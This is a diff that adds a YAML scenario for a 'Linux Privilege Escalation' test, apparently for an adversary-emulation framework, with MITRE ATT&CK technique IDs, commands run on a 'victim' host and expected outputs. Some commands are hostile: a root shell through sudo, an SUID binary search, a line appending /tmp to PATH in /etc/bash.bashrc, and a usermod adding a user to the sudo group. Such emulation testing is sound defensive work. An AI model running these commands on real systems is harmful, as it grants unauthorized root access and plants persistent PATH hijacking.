@@ -1,0 +1,20 @@
+scenario: Linux Privilege Escalation
+tests:
+- technique: T1037
+  command: sudo -n -l
+  target: victim
+  expected_output: (ALL) NOPASSWD
+- technique: T1548.003
+  command: sudo /bin/bash -c 'id'
+  target: victim
+  expected_output: uid=0\(root\)
+- technique: T1044
+  command: find / -perm -4000 -print
+  target: victim
+  expected_output: /bin/
+- technique: T1574.007
+  command: echo 'export PATH=/tmp:$PATH' >> /etc/bash.bashrc
+  target: victim
+- technique: T1543
+  command: sudo usermod -aG sudo {{VICTIM_USER}}
+  target: victim
